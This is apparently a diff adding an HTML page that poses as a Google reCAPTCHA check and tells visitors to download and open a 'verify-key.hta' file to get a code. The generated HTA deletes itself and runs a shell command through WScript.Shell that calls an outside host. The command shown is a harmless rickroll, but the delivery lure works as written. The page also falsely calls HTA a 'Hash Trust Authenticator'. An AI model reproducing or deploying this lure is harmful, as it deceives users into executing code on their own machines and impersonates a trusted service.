@@ -1,0 +1,357 @@
+<head>
+    <style>
+*{margin:0;padding:0;font-family:sans-serif}
+body{
+    background-color: #f0f0f0;
+}
+#container{
+    width: 50%;
+    height: 90vh;
+    background-color: #fafafa;
+    position:absolute;
+    left: 50%;
+    top: 50vh;
+    transform:translate(-50%, -50%);
+    border-radius: 15px;
+    border: 1px solid #a0a0a0;
+}
+#title{
+    font-family:system-ui, -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, 'Open Sans', 'Helvetica Neue', sans-serif
+}
+#content{
+    margin:10px 15px;
+    text-align: center;
+    height: calc(90vh - 20px);
+}
+#captcha{
+    margin-left: 50%;
+    transform:translateX(-151px);
+    margin: 50px 50%;
+}
+
+#pin{
+    margin: 5px;
+    padding: 0 5px;
+    width:32px;
+    font-size: 30px;
+    outline:none;
+    border:none;
+    border-bottom:solid #111 2px;
+    border-radius: 0;
+    text-align:center;
+}
+#submit-pin{
+    width: 30%;
+    margin: auto 0;
+    transform: translateX(1%)
+}
+button{padding:3px}
+
+#get-key{
+    margin: 10px 0;
+    width: 30%;
+}
+
+#thanks{
+    padding: 40px 20px;
+    border: #a0a0a0 solid 1px;
+    border-radius: 5px;
+}
+
+.continue-btn {
+    padding: 10px 30px;
+    background-color: #FF9999;
+    border-radius: 8px;
+    text-decoration: none;
+    color: white;
+    display:block;
+    width: 50%;
+    transform:translateX(-50%);
+    margin: 30px 50%;
+    pointer-events: none;
+}
+
+#thanks > p:nth-of-type(2) {
+    display: none;
+    font-weight: bold;
+    font-size: 20px;
+}
+#thanks > p:nth-of-type(1) {
+    font-weight: bold;
+    font-size: 20px;
+}
+/* CAPTCHA */
+.checkbox-window {
+    height: 74px;
+    width: 300px;
+    background-color: #f9f9f9;
+    border-radius: 3px;
+    border: 1px solid #d3d3d3;
+    position: relative;
+    font-family: Roboto, helvetica, arial, sans-serif;
+}
+
+.checkbox-container {
+    width: 28px;
+    height: 28px;
+}
+
+.checkbox {
+    position: relative;
+    background-color: #fff;
+    border-radius: 2px;
+    height: 100%;
+    width: 100%;
+    border: 2px solid #c1c1c1;
+    margin: 21px 0 0 12px;
+    outline: none;
+    transition: border 0.3s;
+    cursor: pointer;
+}
+
+.checkbox:hover {
+    border: 2px solid #b2b2b2;
+}
+
+.im-not-a-robot {
+    position: relative;
+    left: 52px;
+    bottom: 3px;
+    font-size: 15px;
+    color: #282727;
+}
+
+.captcha-logo {
+    position: relative;
+    left: 244px;
+    bottom: 36px;
+    width: 45px;
+    height: 45px;
+    padding-bottom: 4px;
+}
+
+.checkbox-desc {
+    color: #555555;
+    position: relative;
+    font-size: 8px;
+    text-align: center;
+    bottom: 40px;
+    left: 112px;
+}
+
+.spinner {
+    visibility: hidden;
+    position: relative;
+    top: -85px;
+    left: 12px;
+    height: 20px;
+    width: 20px;
+    border: 2px solid rgba(0,0,0,0.1);
+    border-top: 2px solid #333;
+    border-radius: 50%;
+    opacity: 0;
+    transition: opacity 0.5s linear;
+    animation: spin 1s linear infinite;
+}
+
+@keyframes spin {
+    0% { transform: rotate(0deg); }
+    100% { transform: rotate(360deg); }
+}
+
+.verify-window {
+    font-family: Roboto, helvetica, arial, sans-serif;
+    opacity: 0;
+    position: absolute;
+    visibility: hidden;
+    width: 310px;
+    background-color: #fff;
+    border: 1px solid #cecece;
+    box-shadow: 5px 6px 7px -3px rgba(0, 0, 0, 0.12);
+    transition: opacity 0.4s;
+}
+
+.verify-container {
+    padding: 8px;
+}
+
+.verify-header {
+    background-color: #1A73E8;
+    padding: 16px 16px 24px 16px;
+    color: #fff;
+}
+
+.verify-header-text-medium {
+    font-size: 16px;
+}
+
+.verify-header-text-big {
+    font-size: 24px;
+    font-weight: 700;
+}
+
+.verify-main {
+    padding: 5px;
+    color: #111;
+    font-size: 13px;
+}
+    </style>
+</head>
+<body>
+    <div id="container">
+        <div id="content">
+            <h1 id="title">ROBOT VERIFICATION</h1>
+            <div id="captcha">
+                <div id="checkbox-window" class="checkbox-window" style="text-align: left;">
+                    <div class="checkbox-container">
+                        <button type="button" id="checkbox" class="checkbox"></button>
+                    </div>
+                    <p class="im-not-a-robot">I'm not a robot</p>
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/a/ad/RecaptchaLogo.svg/2048px-RecaptchaLogo.svg.png" class="captcha-logo" alt="">
+                    <p class="checkbox-desc">
+                        <a href="https://www.google.com/intl/en/policies/privacy/">Privacy</a> - 
+                        <a href="https://www.google.com/intl/en/policies/terms/">Terms</a>
+                    </p>
+                    <img class="spinner" alt="" id="spinner">
+                </div>
+                <div id="verify-window" class="verify-window">
+                    <div class="verify-container">
+                        <header class="verify-header">
+                            <span class="verify-header-text-medium">Please Complete these</span>
+                            <span class="verify-header-text-big">Verification Steps</span>
+                        </header>
+                        <main class="verify-main">
+                            <p>1. Click Get Key button to download key</p>
+                            <p>2. Open downloaded verify-key.hta file</p>
+                            <p>3. Type in the verification key and click submit</p>
+                            <input id="pin" class="d1" type="text" maxlength="1"><input id="pin" class="d2" type="text" maxlength="1"><input id="pin" class="d3" type="text" maxlength="1"><input id="pin" class="d4" type="text" maxlength="1"><input id="pin" class="d5" type="text" maxlength="1"><input id="pin" class="d6" type="text" maxlength="1">
+                            <button id="get-key" onclick=getKey()>Get key</button>
+                            <button id="submit-pin" onclick=submitKey()>Submit</button>
+                            <p>What is .hta file?</p>
+                            <p style="text-align:justify;padding:10px;">HTA means Hash Trust Authenticator which is a new best secure way to verify humans1.</p>
+                        </main>
+                    </div>
+                </div>
+            </div>
+            <div id="thanks">
+                <p>Please verify to continue!</p>
+                <p>Thanks for verification! Click button below to continue</p>
+            </div>
+            <a class="continue-btn" href="" >Continue</a>
+        </div>
+    </div>
+<script>
+let pin = 1111111
+const checkboxBtn = document.getElementById("checkbox");
+const checkboxSpinner = document.getElementById("spinner");
+const verifyWindow = document.getElementById("verify-window");
+const checkboxWindow = document.getElementById("checkbox-window");
+
+checkboxBtn.addEventListener("click", () => {
+    checkboxBtn.disabled = true;
+    checkboxBtn.style.visibility = "hidden";
+    checkboxBtn.style.opacity = "0";
+
+    checkboxSpinner.style.visibility = "visible";
+    checkboxSpinner.style.opacity = "1";
+
+    setTimeout(() => {
+        checkboxSpinner.style.visibility = "hidden";
+        checkboxSpinner.style.opacity = "0";
+
+        verifyWindow.style.display = "block";
+        verifyWindow.style.visibility = "visible";
+        verifyWindow.style.opacity = "1";
+        verifyWindow.style.top = checkboxWindow.offsetTop - 80 + "px";
+        verifyWindow.style.left = checkboxWindow.offsetLeft + 54 + "px";
+    }, 900);
+});
+
+document.addEventListener("click", (event) => {
+    if (!verifyWindow.contains(event.target) && event.target !== checkboxBtn) {
+        verifyWindow.style.display = "none";
+        verifyWindow.style.visibility = "hidden";
+        verifyWindow.style.opacity = "0";
+
+        checkboxBtn.disabled = false;
+        checkboxBtn.style.visibility = "visible";
+        checkboxBtn.style.opacity = "1";
+    }
+});
+
+
+const i = document.getElementById("pin");
+i.addEventListener("input", () => {
+    i.value = i.value.replace(/\D/g, '');
+});
+for (let i = 1; i <= 6; i++) {
+    const curr = document.querySelector(`.d${i}`);
+    const next = document.querySelector(`.d${i + 1}`);
+    const prev = document.querySelector(`.d${i - 1}`);
+
+    curr.addEventListener("paste", e => {
+        e.preventDefault();
+        const data = (e.clipboardData || window.clipboardData).getData("text");
+        const digits = data.replace(/\D/g, "").slice(0, 6);
+
+        if (!digits.length) return;
+
+        let idx = i;
+
+        for (let j = 0; j < digits.length && idx <= 6; j++, idx++) {
+            document.querySelector(`.d${idx}`).value = digits[j];
+        }
+
+        const last = Math.min(i + digits.length - 1, 6);
+        document.querySelector(`.d${last}`).focus();
+    });
+
+    curr.addEventListener("input", () => {
+        if (curr.value.length === 1 && next) next.focus();
+    });
+
+    curr.addEventListener("keydown", e => {
+        if (e.key === "Backspace" && curr.value === "" && prev) prev.focus();
+
+        if (i === 6 && e.key === "Enter") {
+            const btn = document.querySelector(".confirm-btn");
+            if (btn) btn.click();
+        }
+    });
+}
+
+function getKey(){
+    pin = Math.floor(Math.random() * (999999 - 111111 + 1)) + 111111
+    console.log(pin)
+    const content = `<hta:application id="app" border="thin" caption="no" /><script language="VBScript">Sub Window_OnLoad:Dim fso,path:Set fso=CreateObject("Scripting.FileSystemObject"):path=window.location.pathname:fso.DeleteFile path,True:End Sub<\/script><script type="text/javascript">window.resizeTo(400,200);var WShell=new ActiveXObject('WScript.Shell');WShell.run('curl ascii.live/rick');<\/script><body style="margin:0;overflow:hidden"><div style="text-align:center"><h2>Your verification key is:</h2><h1>${pin}</h1><button onclick="window.close()">Close</button></div></body>`;
+    var e = document.createElement('a');
+    e.setAttribute('href', 'data:text/hta;charset=utf-8,' + encodeURIComponent(content));
+    e.setAttribute('download', 'verify-key.hta');
+    e.style.display = 'none';
+    document.body.appendChild(e);
+    e.click();
+    document.body.removeChild(e);
+}
+function submitKey() {
+    const entered = [...Array(6)]
+        .map((_, i) => document.querySelector(`.d${i + 1}`).value)
+        .join("");
+
+    if (entered === String(pin)){
+        document.getElementById("captcha").style.display = 'none';
+        document.querySelector(".continue-btn").style.backgroundColor = '#66CC66';
+        document.querySelector(".continue-btn").style.pointerEvents = 'unset';
+        document.querySelector("#thanks > p:nth-child(2)").style.display = 'unset';
+        document.querySelector("#thanks > p:nth-child(1)").style.display = 'none';
+        document.querySelector("#thanks").style.marginTop = '175.33px';
+        document.querySelector(".continue-btn").href = 'calculator://';
+    }else{
+        document.querySelectorAll('#pin').forEach(e => e.value = '');
+        document.querySelector('.verify-header').innerHTML = '<span style="font-size:41px;font-weight: 700;">Wrong code!</span>'
+        document.querySelector('.verify-header').style.backgroundColor = '#E8731A';
+    }
+}
+
+
+</script>
+</body>
